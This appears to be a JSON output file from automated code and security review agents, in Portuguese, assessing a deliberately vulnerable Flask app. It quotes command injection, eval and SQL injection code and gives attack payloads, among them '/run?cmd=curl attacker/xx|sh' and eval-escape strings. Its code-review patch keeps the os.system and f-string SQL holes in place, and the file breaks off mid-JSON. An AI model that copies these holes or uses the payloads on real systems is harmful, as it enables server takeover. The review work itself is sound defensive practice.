@@ -1,0 +1,478 @@
+{
+  "case_id": "case1",
+  "models": {
+    "code": "openai/gpt-5",
+    "security": "openai/gpt-5",
+    "log": "openai/gpt-5"
+  },
+  "review": {
+    "summary": {
+      "overall_assessment": "Exemplo funcional mínimo, mas com vários problemas que impactam corretude, robustez, desempenho e manutenção. Útil para prototipagem, porém requer ajustes para uso confiável.",
+      "risk_level": "HIGH",
+      "key_improvements": [
+        "Tornar o contador /hits thread-safe e consistente entre processos; idealmente persistir em storage (DB/Redis).",
+        "Melhorar o acesso ao banco: validação de tipos (ex.: limit), tratamento de erros e uso consistente de conexões/cursores.",
+        "Fortalecer tratamento de erros e logging estruturado (substituir prints por app.logger, retornar códigos HTTP adequados).",
+        "Clarificar comportamento do endpoint /run (remover lógica morta, considerar retorno do status da execução e timeouts).",
+        "Separar configuração por ambiente (evitar definir DEBUG em código-fonte; preparar para deploy via WSGI).",
+        "Revisar desempenho da consulta com LIKE '%q%' e impor limites razoáveis (ex.: clamp em limit).",
+        "Encaminhar tópicos de segurança ao SecurityReviewAgent: montagem de SQL com dados de entrada, execução de comandos do SO, uso de eval, DEBUG e SECRET_KEY em código."
+      ]
+    },
+    "findings": [
+      {
+        "id": "F001",
+        "title": "Incremento de estado global sem sincronização causa condições de corrida",
+        "category": "RELIABILITY",
+        "severity": "HIGH",
+        "location": {
+          "file": "input_code",
+          "line_start": 27,
+          "line_end": 29,
+          "snippet": "@app.route(\"/hits\")\r\ndef hits():\r\n    STATE[\"hits\"] += 1"
+        },
+        "description": "O endpoint /hits incrementa um contador em um dicionário global sem qualquer sincronização. Em servidores WSGI multi-thread, a operação read-modify-write não é atômica, podendo perder incrementos. Em ambientes multi-processo, o valor também ficará inconsistente.",
+        "why_it_matters": "Falhas intermitentes e contagens inconsistentes são difíceis de reproduzir e degradam a confiabilidade da aplicação.",
+        "recommendation": "Sincronizar o acesso com um Lock para evitar race conditions no processo atual e, para consistência entre processos/instâncias, mover o estado para um backend compartilhado (ex.: DB/Redis).",
+        "example_fix": "import threading\nLOCK = threading.Lock()\n\n@app.route(\"/hits\")\ndef hits():\n    with LOCK:\n        STATE[\"hits\"] += 1\n    return jsonify(STATE)",
+        "references": [
+          "https://docs.python.org/3/library/threading.html#lock-objects",
+          "https://flask.palletsprojects.com/en/latest/patterns/caching/#server-side-caching"
+        ]
+      },
+      {
+        "id": "F002",
+        "title": "Lógica morta e ausência de verificação de retorno em /run",
+        "category": "RELIABILITY",
+        "severity": "MEDIUM",
+        "location": {
+          "file": "input_code",
+          "line_start": 19,
+          "line_end": 25,
+          "snippet": "@app.route(\"/run\")\r\ndef run_cmd():\r\n    cmd = request.args.get(\"cmd\", \"echo hi\")\r\n    if \"safe\" in cmd:\r\n        pass\r\n    os.system(cmd)\r\n    return \"ok\""
+        },
+        "description": "A condição if \"safe\" in cmd: pass não tem efeito (lógica morta) e confunde manutenção. Além disso, o retorno de os.system não é verificado, e a chamada é potencialmente bloqueante sem timeout.",
+        "why_it_matters": "Código confuso e silencioso dificulta diagnóstico de erros e pode bloquear workers sob condições adversas.",
+        "recommendation": "Remover a condição morta e, idealmente, capturar o código de saída e aplicar um timeout usando subprocess.run. Caso manter o contrato de resposta, registrar status via logs.",
+        "example_fix": "import subprocess\n\n@app.route(\"/run\")\ndef run_cmd():\n    cmd = request.args.get(\"cmd\", \"echo hi\")\n    try:\n        completed = subprocess.run(cmd, shell=True, timeout=10)\n        app.logger.info(\"/run executed\", extra={\"cmd\": cmd, \"returncode\": completed.returncode})\n    except subprocess.TimeoutExpired:\n        return jsonify(error=\"command timed out\"), 504\n    except Exception:\n        app.logger.exception(\"/run error\")\n        return jsonify(error=\"command failed\"), 500\n    return \"ok\"",
+        "references": [
+          "https://docs.python.org/3/library/subprocess.html#subprocess.run"
+        ]
+      },
+      {
+        "id": "F003",
+        "title": "Construção de SQL e tipagem de parâmetros frágeis em /search",
+        "category": "BUG",
+        "severity": "HIGH",
+        "location": {
+          "file": "input_code",
+          "line_start": 9,
+          "line_end": 18,
+          "snippet": "q = request.args.get(\"q\", \"\")\r\nlimit = request.args.get(\"limit\", \"1000\")\r\nsql = f\"SELECT id,name FROM items WHERE name LIKE '%{q}%' LIMIT {limit}\"\r\nconn = get_db()\r\ncur = conn.cursor()\r\ntry:\r\n    rows = cur.execute(sql).fetchall()\r\nexcept Exception as e:\r\n    print(\"db error:\", e)\r\n    rows = []"
+        },
+        "description": "O parâmetro limit é tratado como string e pode causar erros ou comportamento inesperado. A montagem do SQL via concatenação/formatação é frágil a caracteres especiais (ex.: aspas) e propensa a falhas de execução.",
+        "why_it_matters": "Erros de sintaxe e exceções intermitentes no banco degradam a experiência do usuário e complicam a manutenção.",
+        "recommendation": "Converter e validar limit como inteiro com faixa máxima razoável. Evitar montar SQL manualmente; preferir parâmetros do driver para reduzir erros de citação e tipagem.",
+        "example_fix": "limit_param = request.args.get(\"limit\", \"1000\")\ntry:\n    limit = max(1, min(int(limit_param), 1000))\nexcept (ValueError, TypeError):\n    return jsonify(error=\"invalid limit\"), 400\nsql = \"SELECT id,name FROM items WHERE name LIKE ? LIMIT ?\"\nrows = cur.execute(sql, (f\"%{q}%\", limit)).fetchall()",
+        "references": [
+          "https://docs.python.org/3/library/sqlite3.html#using-placeholders",
+          "https://docs.python.org/3/library/functions.html#int"
+        ]
+      },
+      {
+        "id": "F004",
+        "title": "Tratamento de erros insuficiente em /search e /calc",
+        "category": "RELIABILITY",
+        "severity": "MEDIUM",
+        "location": {
+          "file": "input_code",
+          "line_start": 13,
+          "line_end": 29,
+          "snippet": "except Exception as e:\r\n    print(\"db error:\", e)\r\n    rows = []\r\n...\r\nreturn jsonify(result=eval(expr))"
+        },
+        "description": "Em /search, erros de banco são apenas impressos e a API retorna lista vazia, ocultando falha real. Em /calc, exceções de eval não são tratadas, podendo causar 500.",
+        "why_it_matters": "Erros silenciosos dificultam diagnóstico e levam a respostas incorretas; falta de try/except adequado derruba a requisição.",
+        "recommendation": "Usar app.logger para registrar exceções com stack trace e retornar códigos HTTP adequados (ex.: 500 para erro de banco, 400 para entrada inválida). Envolver eval em try/except e padronizar resposta de erro.",
+        "example_fix": "try:\n    rows = cur.execute(sql).fetchall()\nexcept Exception:\n    app.logger.exception(\"Database error on /search\")\n    return jsonify(error=\"database error\"), 500\n...\ntry:\n    result = eval(expr)\nexcept Exception:\n    app.logger.exception(\"Error evaluating expression\")\n    return jsonify(error=\"invalid expression\"), 400\nreturn jsonify(result=result)",
+        "references": [
+          "https://flask.palletsprojects.com/en/latest/logging/",
+          "https://developer.mozilla.org/en-US/docs/Web/HTTP/Status#client_error_responses"
+        ]
+      },
+      {
+        "id": "F005",
+        "title": "Gerenciamento de conexão SQLite e legibilidade do resultado",
+        "category": "MAINTAINABILITY",
+        "severity": "MEDIUM",
+        "location": {
+          "file": "input_code",
+          "line_start": 6,
+          "line_end": 11,
+          "snippet": "def get_db():\r\n    return sqlite3.connect(\"app.db\")"
+        },
+        "description": "A conexão é criada a cada chamada sem row_factory, e o fluxo não utiliza context manager. O acesso por índices numéricos nos resultados reduz legibilidade.",
+        "why_it_matters": "Melhor controle de recursos e resultados nomeados facilitam manutenção e reduzem erros.",
+        "recommendation": "Configurar row_factory=sqlite3.Row no get_db e preferir context manager para conexão/cursores. Opcionalmente, usar padrão do Flask com g e teardown_appcontext.",
+        "example_fix": "def get_db():\n    conn = sqlite3.connect(\"app.db\")\n    conn.row_factory = sqlite3.Row\n    return conn\n\nwith get_db() as conn:\n    cur = conn.cursor()\n    rows = cur.execute(sql, params).fetchall()",
+        "references": [
+          "https://docs.python.org/3/library/sqlite3.html#sqlite3.Connection.row_factory",
+          "https://flask.palletsprojects.com/en/latest/patterns/sqlite3/"
+        ]
+      },
+      {
+        "id": "F006",
+        "title": "Configuração e deploy: DEBUG e servidor embutido",
+        "category": "ARCHITECTURE",
+        "severity": "MEDIUM",
+        "location": {
+          "file": "input_code",
+          "line_start": 3,
+          "line_end": 4,
+          "snippet": "app = Flask(__name__)\r\napp.config[\"DEBUG\"] = True"
+        },
+        "description": "Configuração fixa no código e uso do servidor embutido via app.run são adequados apenas para desenvolvimento.",
+        "why_it_matters": "Separar configurações por ambiente e usar um servidor WSGI apropriado melhoram previsibilidade e desempenho em produção.",
+        "recommendation": "Ler configurações de variáveis de ambiente ou classes de configuração e executar em produção com um servidor WSGI (ex.: gunicorn/uwsgi).",
+        "example_fix": "app.config.from_mapping(DEBUG=os.getenv(\"FLASK_DEBUG\", \"0\") == \"1\")\n# Execução em produção via: gunicorn 'exemplo_min_flask:app'",
+        "references": [
+          "https://flask.palletsprojects.com/en/latest/config/",
+          "https://flask.palletsprojects.com/en/latest/deploying/wsgi-standalone/"
+        ]
+      },
+      {
+        "id": "F007",
+        "title": "Estilo de importação e consistência (PEP 8)",
+        "category": "READABILITY",
+        "severity": "LOW",
+        "location": {
+          "file": "input_code",
+          "line_start": 1,
+          "line_end": 2,
+          "snippet": "import os, sqlite3\r\nfrom flask import Flask, request, jsonify"
+        },
+        "description": "Múltiplos imports na mesma linha prejudicam diffs e legibilidade.",
+        "why_it_matters": "Estilo consistente facilita revisão e manutenção.",
+        "recommendation": "Um import por linha, agrupado por categorias (padrão, terceiros, local), e ordenado.",
+        "example_fix": "import os\nimport sqlite3\nfrom flask import Flask, request, jsonify",
+        "references": [
+          "https://peps.python.org/pep-0008/#imports"
+        ]
+      },
+      {
+        "id": "F008",
+        "title": "Consulta com LIKE '%q%' tende a escanear tabela",
+        "category": "PERFORMANCE",
+        "severity": "MEDIUM",
+        "location": {
+          "file": "input_code",
+          "line_start": 11,
+          "line_end": 13,
+          "snippet": "q = request.args.get(\"q\", \"\")\r\nlimit = request.args.get(\"limit\", \"1000\")\r\nsql = f\"SELECT id,name FROM items WHERE name LIKE '%{q}%' LIMIT {limit}\""
+        },
+        "description": "O padrão '%termo%' impede uso efetivo de índices, levando a varreduras completas.",
+        "why_it_matters": "Pode degradar desempenho em bases maiores.",
+        "recommendation": "Avaliar alternativas como FTS5 no SQLite para busca textual, ou padrões que permitam índices (ex.: 'q%'), além de impor limites máximos e paginação.",
+        "example_fix": "CREATE VIRTUAL TABLE items_fts USING fts5(name);\n-- Consultas via MATCH e limitar resultados/paginar.",
+        "references": [
+          "https://www.sqlite.org/fts5.html",
+          "https://www.sqlite.org/optoverview.html#the_like_optimization"
+        ]
+      }
+    ],
+    "tests": {
+      "missing_tests": [
+        "Testes de integração para cada endpoint (/search, /run, /calc, /hits) via Flask test client",
+        "Testes de concorrência para /hits (múltiplas threads) evidenciando consistência do contador",
+        "Tratamento de erros de banco em /search (ex.: simular falha para verificar retorno 500 e log)",
+        "Validação de parâmetros em /search: limit não numérico, negativo, muito grande (esperar clamp e/ou 400)",
+        "Casos de /search com q contendo aspas, caracteres especiais e unicode",
+        "Casos de /calc: expressão inválida, divisão por zero, expressão vazia (esperar 400)",
+        "Cobertura de /run: tempo de execução longo (timeout), comando que falha (verificar logs/retorno)"
+      ],
+      "suggested_cases": [
+        "Garantir que a conexão ao DB é fechada mesmo em exceção (ex.: mock do connect/close)",
+        "Testar paginação/limite superior em /search para evitar respostas muito grandes",
+        "Validar formato da resposta (JSON) e códigos HTTP para erros e sucesso"
+      ]
+    },
+    "patch": {
+      "type": "unified_diff",
+      "diff": "--- a/input_code\n+++ b/input_code\n@@\n-# exemplo_min_flask.py\r\n-import os, sqlite3\r\n-from flask import Flask, request, jsonify\r\n+#!/usr/bin/env python3\r\n+# exemplo_min_flask.py\r\n+import os\r\n+import sqlite3\r\n+import threading\r\n+from flask import Flask, request, jsonify\r\n@@\n-app = Flask(__name__)\r\n-app.config[\"DEBUG\"] = True\r\n-SECRET_KEY = \"dev-secret-123\"\r\n-STATE = {\"hits\": 0}\r\n+app = Flask(__name__)\r\n+app.config[\"DEBUG\"] = True\r\n+SECRET_KEY = \"dev-secret-123\"\r\n+STATE = {\"hits\": 0}\r\n+LOCK = threading.Lock()\r\n@@\n-def get_db():\r\n-    return sqlite3.connect(\"app.db\")\r\n+def get_db():\r\n+    conn = sqlite3.connect(\"app.db\")\r\n+    conn.row_factory = sqlite3.Row\r\n+    return conn\r\n@@\n @app.route(\"/search\")\r\n def search():\r\n     q = request.args.get(\"q\", \"\")\r\n-    limit = request.args.get(\"limit\", \"1000\")\r\n-    sql = f\"SELECT id,name FROM items WHERE name LIKE '%{q}%' LIMIT {limit}\"\r\n+    limit_param = request.args.get(\"limit\", \"1000\")\r\n+    try:\r\n+        limit = max(1, min(int(limit_param), 1000))\r\n+    except (ValueError, TypeError):\r\n+        return jsonify(error=\"invalid limit\"), 400\r\n+    sql = f\"SELECT id,name FROM items WHERE name LIKE '%{q}%' LIMIT {limit}\"\r\n     conn = get_db()\r\n     cur = conn.cursor()\r\n     try:\r\n-        rows = cur.execute(sql).fetchall()\r\n-    except Exception as e:\r\n-        print(\"db error:\", e)\r\n-        rows = []\r\n+        rows = cur.execute(sql).fetchall()\r\n+    except Exception:\r\n+        app.logger.exception(\"Database error on /search\")\r\n+        return jsonify(error=\"database error\"), 500\r\n     finally:\r\n         conn.close()\r\n     return jsonify([{\"id\": r[0], \"name\": r[1]} for r in rows])\r\n@@\n @app.route(\"/run\")\r\n def run_cmd():\r\n     cmd = request.args.get(\"cmd\", \"echo hi\")\r\n-    if \"safe\" in cmd:\r\n-        pass\r\n     os.system(cmd)\r\n     return \"ok\"\r\n@@\n @app.route(\"/calc\")\r\n def calc():\r\n     expr = request.args.get(\"expr\", \"1+1\")\r\n-    return jsonify(result=eval(expr))\r\n+    try:\r\n+        result = eval(expr)\r\n+    except Exception:\r\n+        app.logger.exception(\"Error evaluating expression\")\r\n+        return jsonify(error=\"invalid expression\"), 400\r\n+    return jsonify(result=result)\r\n@@\n @app.route(\"/hits\")\r\n def hits():\r\n-    STATE[\"hits\"] += 1\r\n+    with LOCK:\r\n+        STATE[\"hits\"] += 1\r\n     return jsonify(STATE)\r\n"
+    }
+  },
+  "security": {
+    "summary": {
+      "overall_assessment": "Aplicação expõe múltiplas vias de execução arbitrária (RCE), SQL injection e misconfigurações críticas (DEBUG e secret hardcoded), todas acessíveis externamente e sem controle de acesso. Risco crítico.",
+      "overall_risk": "CRITICAL",
+      "threat_areas": [
+        "RCE",
+        "INJECTION",
+        "AUTHZ",
+        "SECRETS",
+        "MISCONFIG",
+        "INFO_DISCLOSURE",
+        "RATE_LIMITING",
+        "AUTHN"
+      ],
+      "key_improvements": [
+        "Remover ou isolar completamente endpoints perigosos (/run, /calc) atrás de autenticação/autorização forte; idealmente desabilitá-los em produção.",
+        "Parametrizar consultas SQL e validar/sanitizar todos os parâmetros de entrada (ex.: clamp e tipagem de limit).",
+        "Desabilitar DEBUG e não expor o servidor de desenvolvimento; usar servidor WSGI próprio de produção.",
+        "Gerenciar SECRET_KEY via variáveis de ambiente/segredo seguro; nunca hardcode no código.",
+        "Implementar rate limiting e monitoração para endpoints potencialmente caros/sensíveis."
+      ]
+    },
+    "findings": [
+      {
+        "id": "S001",
+        "title": "Execução de comandos do SO via os.system exposta em /run (RCE)",
+        "category": "RCE",
+        "severity": "CRITICAL",
+        "cwe": "CWE-78",
+        "owasp": "OWASP Top 10 2021 - A03: Injection",
+        "location": {
+          "file": "input_code",
+          "line_start": 31,
+          "line_end": 35,
+          "snippet": "cmd = request.args.get(\"cmd\", \"echo hi\")\nif \"safe\" in cmd:\n    pass\nos.system(cmd)\nreturn \"ok\""
+        },
+        "affected_components": [
+          "HTTP endpoint GET /run"
+        ],
+        "exposure": "EXTERNAL",
+        "likelihood": "HIGH",
+        "impact": "HIGH",
+        "risk_rating": "CRITICAL",
+        "description": "O endpoint /run executa qualquer comando fornecido pelo usuário com os.system, permitindo execução arbitrária no servidor. Não há autenticação/autorização nem whitelisting, tornando a exploração trivial.",
+        "exploit_scenario": "Um atacante envia /run?cmd=curl%20attacker/xx|sh para baixar e executar payload malicioso, obtendo controle do host.",
+        "recommendation": "Remover este endpoint em produção. Se absolutamente necessário, proteger com autenticação forte (token/MTLS), whitelisting estrito de comandos, e usar subprocess.run com shell=False, timeouts e captura de saída. Restringir o acesso por rede (firewall/VPN).",
+        "example_fix": "from flask import abort\nimport shlex, subprocess\n\n@app.route(\"/run\")\ndef run_cmd():\n    admin_token = os.getenv(\"ADMIN_TOKEN\")\n    if not admin_token or request.headers.get(\"X-Admin-Token\") != admin_token:\n        return jsonify(error=\"forbidden\"), 403\n    cmd = request.args.get(\"cmd\", \"echo hi\")\n    allowed = {\"echo\", \"uptime\"}\n    parts = shlex.split(cmd)\n    if not parts or parts[0] not in allowed:\n        return jsonify(error=\"command not allowed\"), 400\n    try:\n        c = subprocess.run(parts, capture_output=True, timeout=5)\n        return jsonify(code=c.returncode, stdout=c.stdout.decode(\"utf-8\", errors=\"ignore\")[:4096])\n    except subprocess.TimeoutExpired:\n        return jsonify(error=\"timeout\"), 504",
+        "references": [
+          "https://cwe.mitre.org/data/definitions/78.html",
+          "https://owasp.org/Top10/A03_2021-Injection/",
+          "https://cheatsheetseries.owasp.org/cheatsheets/Command_Injection_Defense_Cheat_Sheet.html"
+        ]
+      },
+      {
+        "id": "S002",
+        "title": "Avaliação de expressão com eval em /calc permite execução arbitrária de código (RCE)",
+        "category": "RCE",
+        "severity": "CRITICAL",
+        "cwe": "CWE-94",
+        "owasp": "OWASP Top 10 2021 - A03: Injection",
+        "location": {
+          "file": "input_code",
+          "line_start": 39,
+          "line_end": 40,
+          "snippet": "expr = request.args.get(\"expr\", \"1+1\")\nreturn jsonify(result=eval(expr))"
+        },
+        "affected_components": [
+          "HTTP endpoint GET /calc"
+        ],
+        "exposure": "EXTERNAL",
+        "likelihood": "HIGH",
+        "impact": "HIGH",
+        "risk_rating": "CRITICAL",
+        "description": "O uso de eval em entrada controlada pelo usuário permite execução de código Python no servidor. Mesmo com restrição de globals, existem técnicas de escape via atributos e objetos já carregados.",
+        "exploit_scenario": "Um invasor avalia uma payload que acessa classes internas e executa comandos/leitura de arquivos, comprometendo o sistema.",
+        "recommendation": "Remover eval. Para cálculo, implemente um avaliador seguro que parseie a AST e permita apenas operações aritméticas básicas, ou use uma biblioteca dedicada. Trate erros e retorne 400 para expressões inválidas.",
+        "example_fix": "import ast\nOPS = {ast.Add: lambda a,b:a+b, ast.Sub: lambda a,b:a-b, ast.Mult: lambda a,b:a*b, ast.Div: lambda a,b:a/b, ast.FloorDiv: lambda a,b:a//b, ast.Mod: lambda a,b:a%b, ast.Pow: lambda a,b:a**b, ast.UAdd: lambda a:+a, ast.USub: lambda a:-a}\n\ndef safe_eval(expr):\n    def _ev(n):\n        if isinstance(n, ast.Num): return n.n\n        if isinstance(n, ast.Constant) and isinstance(n.value,(int,float)): return n.value\n        if isinstance(n, ast.BinOp) and type(n.op) in OPS: return OPS[type(n.op)](_ev(n.left), _ev(n.right))\n        if isinstance(n, ast.UnaryOp) and type(n.op) in OPS: return OPS[type(n.op)](_ev(n.operand))\n        raise ValueError(\"unsupported\")\n    return _ev(ast.parse(expr, mode=\"eval\").body)\n\n@app.route(\"/calc\")\ndef calc():\n    expr = request.args.get(\"expr\", \"1+1\")\n    try:\n        return jsonify(result=safe_eval(expr))\n    except Exception:\n        return jsonify(error=\"invalid expression\"), 400",
+        "references": [
+          "https://cwe.mitre.org/data/definitions/94.html",
+          "https://owasp.org/www-community/attacks/Code_Injection",
+          "https://docs.python.org/3/library/ast.html"
+        ]
+      },
+      {
+        "id": "S003",
+        "title": "SQL Injection em /search por interpolação direta de parâmetros",
+        "category": "INJECTION",
+        "severity": "HIGH",
+        "cwe": "CWE-89",
+        "owasp": "OWASP Top 10 2021 - A03: Injection",
+        "location": {
+          "file": "input_code",
+          "line_start": 15,
+          "line_end": 21,
+          "snippet": "q = request.args.get(\"q\", \"\")\nlimit = request.args.get(\"limit\", \"1000\")\nsql = f\"SELECT id,name FROM items WHERE name LIKE '%{q}%' LIMIT {limit}\"\n...\nrows = cur.execute(sql).fetchall()"
+        },
+        "affected_components": [
+          "HTTP endpoint GET /search",
+          "SQLite database app.db"
+        ],
+        "exposure": "EXTERNAL",
+        "likelihood": "HIGH",
+        "impact": "MEDIUM",
+        "risk_rating": "HIGH",
+        "description": "A query é montada via f-string com dados do usuário (q e limit). Isso permite manipular a cláusula WHERE/LIMIT e possivelmente inferir/ler dados além do pretendido. A falta de parametrização e validação de tipos agrava o risco.",
+        "exploit_scenario": "Um atacante usa q=%' OR 1=1 -- e limit com valores extremos para enumerar registros e exfiltrar dados.",
+        "recommendation": "Usar placeholders do driver (?), validar e limitar 'limit' a um inteiro dentro de faixa segura, e escapar padrões de busca conforme necessário.",
+        "example_fix": "q = request.args.get(\"q\", \"\")\nlimit_param = request.args.get(\"limit\", \"100\")\ntry:\n    limit = max(1, min(int(limit_param), 1000))\nexcept (ValueError, TypeError):\n    return jsonify(error=\"invalid limit\"), 400\nsql = \"SELECT id,name FROM items WHERE name LIKE ? LIMIT ?\"\nrows = cur.execute(sql, (f\"%{q}%\", limit)).fetchall()",
+        "references": [
+          "https://cwe.mitre.org/data/definitions/89.html",
+          "https://owasp.org/www-community/attacks/SQL_Injection",
+          "https://docs.python.org/3/library/sqlite3.html#using-placeholders"
+        ]
+      },
+      {
+        "id": "S004",
+        "title": "DEBUG habilitado e servidor exposto em 0.0.0.0 (misconfiguração crítica)",
+        "category": "MISCONFIG",
+        "severity": "HIGH",
+        "cwe": "CWE-215",
+        "owasp": "OWASP Top 10 2021 - A05: Security Misconfiguration",
+        "location": {
+          "file": "input_code",
+          "line_start": 5,
+          "line_end": 8,
+          "snippet": "app = Flask(__name__)\napp.config[\"DEBUG\"] = True\nSECRET_KEY = \"dev-secret-123\"\nSTATE = {\"hits\": 0}"
+        },
+        "affected_components": [
+          "Flask runtime (Werkzeug debugger)",
+          "Processo do servidor exposto na rede"
+        ],
+        "exposure": "EXTERNAL",
+        "likelihood": "HIGH",
+        "impact": "HIGH",
+        "risk_rating": "HIGH",
+        "description": "Rodar com DEBUG=True em um processo exposto pode revelar stack traces detalhados e, dependendo da configuração, expor o console interativo do Werkzeug a atacantes, possibilitando execução de código e vazamento de informações.",
+        "exploit_scenario": "Erro em qualquer endpoint retorna página de debug com variáveis internas e potencial console interativo explorável.",
+        "recommendation": "Desligar DEBUG por padrão e controlá-lo por variável de ambiente. Nunca usar o servidor embutido em produção; usar WSGI (gunicorn/uwsgi) e restringir bind de desenvolvimento a 127.0.0.1.",
+        "example_fix": "app.config[\"DEBUG\"] = os.getenv(\"FLASK_DEBUG\", \"0\") == \"1\"\nif __name__ == \"__main__\":\n    host = os.getenv(\"FLASK_RUN_HOST\", \"127.0.0.1\")\n    port = int(os.getenv(\"FLASK_RUN_PORT\", \"5000\"))\n    app.run(host, port, debug=app.config[\"DEBUG\"])",
+        "references": [
+          "https://owasp.org/Top10/A05_2021-Security_Misconfiguration/",
+          "https://flask.palletsprojects.com/en/latest/deploying/",
+          "https://werkzeug.palletsprojects.com/en/latest/debug/#security"
+        ]
+      },
+      {
+        "id": "S005",
+        "title": "SECRET_KEY hardcoded no código-fonte",
+        "category": "SECRETS",
+        "severity": "HIGH",
+        "cwe": "CWE-798",
+        "owasp": "OWASP Top 10 2021 - A02: Cryptographic Failures",
+        "location": {
+          "file": "input_code",
+          "line_start": 7,
+          "line_end": 7,
+          "snippet": "SECRET_KEY = \"dev-secret-123\""
+        },
+        "affected_components": [
+          "Gerenciamento de segredos/configuração de app"
+        ],
+        "exposure": "EXTERNAL",
+        "likelihood": "MEDIUM",
+        "impact": "HIGH",
+        "risk_rating": "HIGH",
+        "description": "Chaves secretas hardcoded podem vazar via controle de versão e permitem forjar cookies de sessão/CSRF e outras que dependam do SECRET_KEY. Mesmo que a app atual não use sessões, é uma prática insegura com alto impacto potencial.",
+        "exploit_scenario": "Um atacante que obteve o repositório ou observou o valor pode assinar/forjar tokens de sessão, escalando privilégios.",
+        "recommendation": "Carregar SECRET_KEY de variável de ambiente ou gerenciador de segredos; usar valor criptograficamente forte e rotacionável. Nunca commitar segredos.",
+        "example_fix": "app.config[\"SECRET_KEY\"] = os.getenv(\"SECRET_KEY\") or os.urandom(32)",
+        "references": [
+          "https://cwe.mitre.org/data/definitions/798.html",
+          "https://owasp.org/Top10/A02_2021-Cryptographic_Failures/",
+          "https://flask.palletsprojects.com/en/latest/config/#SECRET_KEY"
+        ]
+      },
+      {
+        "id": "S006",
+        "title": "Ausência de autenticação/autorização em endpoints sensíveis (/run, /calc)",
+        "category": "AUTHZ",
+        "severity": "HIGH",
+        "cwe": "CWE-285",
+        "owasp": "OWASP Top 10 2021 - A01: Broken Access Control",
+        "location": {
+          "file": "input_code",
+          "line_start": 29,
+          "line_end": 40,
+          "snippet": "@app.route(\"/run\")\n...\n@app.route(\"/calc\")"
+        },
+        "affected_components": [
+          "HTTP endpoints GET /run, GET /calc"
+        ],
+        "exposure": "EXTERNAL",
+        "likelihood": "HIGH",
+        "impact": "HIGH",
+        "risk_rating": "HIGH",
+        "description": "Funções de alto risco (execução de comandos e avaliação de expressões) estão publicamente acessíveis sem qualquer autenticação ou controle de autorização, facilitando exploração imediata.",
+        "exploit_scenario": "Um usuário anônimo chama /run e /calc para executar ações administrativas e RCE.",
+        "recommendation": "Exigir autenticação forte e autorização baseada em papéis para qualquer endpoint sensível. Se não for essencial, remover endpoints ou restringi-los a redes internas (VPN/MTLS).",
+        "example_fix": "def require_admin(req):\n    return req.headers.get(\"X-Admin-Token\") == os.getenv(\"ADMIN_TOKEN\")\n\n@app.route(\"/run\")\ndef run_cmd():\n    if not require_admin(request):\n        return jsonify(error=\"forbidden\"), 403\n    ...",
+        "references": [
+          "https://cwe.mitre.org/data/definitions/285.html",
+          "https://owasp.org/Top10/A01_2021-Broken_Access_Control/"
+        ]
+      },
+      {
+        "id": "S007",
+        "title": "Ausência de rate limiting possibilita abuso/bruteforce e DoS",
+        "category": "RATE_LIMITING",
+        "severity": "MEDIUM",
+        "cwe": "CWE-770",
+        "owasp": "OWASP API Security Top 10 - API4: Lack of Resources & Rate Limiting",
+        "location": {
+          "file": "input_code",
+          "line_start": 13,
+          "line_end": 45,
+          "snippet": "Endpoints públicos sem limites de requisição (/search, /calc, /run, /hits)"
+        },
+        "affected_components": [
+          "Todos os endpoints públicos"
+        ],
+        "exposure": "EXTERNAL",
+        "likelihood": "MEDIUM",
+        "impact": "MEDIUM",
+        "risk_rating": "MEDIUM",
+        "description": "Não há limitação de taxa ou quotas. Em endpoints potencialmente caros/perigosos (/calc, /run, /search), um atacante pode causar exaustão de recursos ou explorar repetidamente.",
+        "exploit_scenario": "Ataques de força bruta ou flooding em /search e /calc causam saturação de CPU/IO e indisponibilidade.",
+        "recommendation": "Implementar rate limiting por IP/chave (ex.: Flask-Limiter), limites por endpoint e respostas com 429. Monitorar e bloquear padrões abusivos.",
+        "example_fix": "from flask_limiter import Limiter\nfrom flask_limiter.util import get_remote_address\nlimiter = Limiter(get_remote_address, app=app, default_limits=[\"200/minute\"]) \n\n@limiter.limit(\"10/minute\")\n@app.route(\"/run\")\ndef run_cmd():\n    ...",
+        "references": [
+          "https://cwe.mitre.org/data/definitions/770.html",
+          "https://owasp.org/API-Security/editions/2023/en/0xa4-unrestricted-resource-consumption/",
+          "https://flask-limiter.readthedocs.io/en/stable/"
+        ]
+      }
+    ],
+    "tests": {
+      "security_tests_missing": [
+        "Teste de autorização: /run e /calc devem retornar 403 sem X-Admin-Token válido.",
+        "Teste de RCE bloqueado em /calc: payloads com atributos/objetos devem falhar (400).",
+        "Teste de SQLi em /search: entradas como q=%' OR 1=1 -- e limit=1; deve não alterar semântica e não vazar erros.",
+        "Teste de validação de limit: valores não numéricos, negativos e muito grandes; esperar 400/clamp.",
+        "Verificar que DEBUG está desabilitado por padrão e que stack traces detalhados não são exibidos.",
+        "Garantir que SECRET_KEY é carregada de variável de ambiente e não é valor hardcoded.",
+        "Teste de rate limiting: exceder limite e validar resposta 429 e cabeçalhos Retry-After."
+      ],
+      "suggested_cases": [
+        {
+          "name": "Proteção do /run com token e whitelist",
+          "type": "security",
+          "notes": "Enviar comandos não permitidos e sem token; esperar 403/400. Com token válido e comando permitido, esperar sucesso e timeout aplicado."
+        },
+        {
+          "name": "SQL Injection negative tests",
+          "type": "security",
+          "notes": "Usar sqlmap contra /search e confirmar que não encontra vetores após parametrização."
+        },
+        {
+          "name": "Calc AST evaluator robustness",
+          "type": "security",
+          "notes": "Payloads como ().__class__.__mro__, __import__('os') devem falhar; apenas números e operadores devem funcionar."
+        }
+      ],
+      "tooling": [
+        "Bandit (análise estática Python) para identificar uso de eval/os.system e hardcoded secrets",
+        "Semgrep com regras Flask/Python de segurança",
+        "OWASP ZAP/DAST para fuzz de endpoints",
+        "sqlmap para validar ausência de SQLi em /search"
+      ]
+    },
+    "patch": {
+      "type": "unified_diff",
